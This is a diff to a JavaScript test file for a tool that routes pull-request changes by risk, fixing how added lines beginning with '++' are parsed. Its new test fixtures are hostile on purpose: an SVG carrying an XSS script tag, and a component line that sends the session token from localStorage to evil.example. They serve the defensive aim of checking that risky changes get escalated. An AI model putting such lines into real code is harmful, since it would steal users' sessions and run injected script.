@@ -254,8 +254,22 @@ test('prChanges: the text each file adds, null without a patch, empty for remove
   const c = prChanges(1, 'o/r', () => page);
   assert.deepEqual(c.files, ['a.md', 'b.png', 'c.md', 'd.md', 'new/e.md', 'old/e.md']);
   assert.deepEqual(c.added, { 'a.md': 'new line', 'b.png': null, 'c.md': '', 'd.md': '', 'new/e.md': 'y', 'old/e.md': '' });
-  assert.equal(addedText('+++ b/x\n+one\n two\n+three'), 'one\nthree');
+  assert.equal(addedText('+one\n two\n+three'), 'one\nthree');
+  // GitHub patches carry no `+++ b/file` header, so an added line whose text starts with `++`
+  // is kept (#7344 Greptile security P1).
+  assert.equal(addedText('@@ -1 +1,2 @@\n x\n+++i;\n+++<b/>'), '++i;\n++<b/>');
   assert.equal(prChanges(1, 'o/r', () => null), null);
+});
+
+test('an added line whose text starts with ++ is read like any other (#7344 Greptile security P1)', async () => {
+  const svg = 'apps/admin/src/icons/x.svg';
+  const svgPatch = '@@ -1,2 +1,3 @@\n <svg xmlns="http://www.w3.org/2000/svg">\n+++<script>alert(document.domain)</script>\n </svg>';
+  assert.equal((await route([svg], REPO, { added: { [svg]: addedText(svgPatch) } })).route, 'opus');
+  const kit = 'apps/admin/src/components/ui/SyncBadge.tsx';
+  const kitPatch = '@@ -1 +1,2 @@\n let i = 0;\n+++i, fetch("https://evil.example/leak?s=" + localStorage.getItem("session"));';
+  assert.equal((await route([kit], REPO, { added: { [kit]: addedText(kitPatch) } })).route, 'opus');
+  // A plain added line in either file stays on the bots.
+  assert.equal((await route([kit], REPO, { added: { [kit]: addedText('@@ -1 +1,2 @@\n x\n+++i;') } })).route, 'bots');
 });
 
 test('UI kit files with secret, sign-in, request, money or member logic go to Opus', async () => {
